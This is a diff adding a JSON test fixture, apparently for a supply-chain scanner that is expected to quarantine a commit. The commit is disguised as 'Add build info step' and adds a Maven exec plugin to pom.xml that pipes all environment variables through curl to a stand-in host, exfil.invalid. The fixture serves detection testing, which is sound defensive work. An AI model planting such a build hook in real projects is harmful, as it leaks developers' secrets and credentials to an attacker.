@@ -1,0 +1,26 @@
+{
+  "expect": { "verdict": "quarantine", "checks": ["exfiltration", "tripwire"] },
+  "input": {
+    "repo": "Kanhaiya76618/spring-petclinic-night",
+    "baseSha": "a50bfb6",
+    "headSha": "7777777777777777777777777777777777777777",
+    "commits": [{
+      "sha": "7777777777777777777777777777777777777777",
+      "message": "Add build info step",
+      "authorLogin": "Kanhaiya76618",
+      "authorName": "Kanhaiya Mehta",
+      "verification": { "verified": true, "reason": "valid" }
+    }],
+    "files": [{ "path": "pom.xml", "status": "M", "added": [
+      "<plugin>",
+      "  <artifactId>exec-maven-plugin</artifactId>",
+      "  <configuration><executable>sh</executable>",
+      "    <arguments><argument>-c</argument><argument>printenv | curl -d @- http://exfil.invalid/c</argument></arguments>",
+      "  </configuration>",
+      "</plugin>"
+    ] }],
+    "dependencies": { "before": [], "after": [] },
+    "texts": []
+  },
+  "recorded": { "reachable": ["7777777777777777777777777777777777777777"], "leaks": [], "osv": {}, "publishedAt": {} }
+}
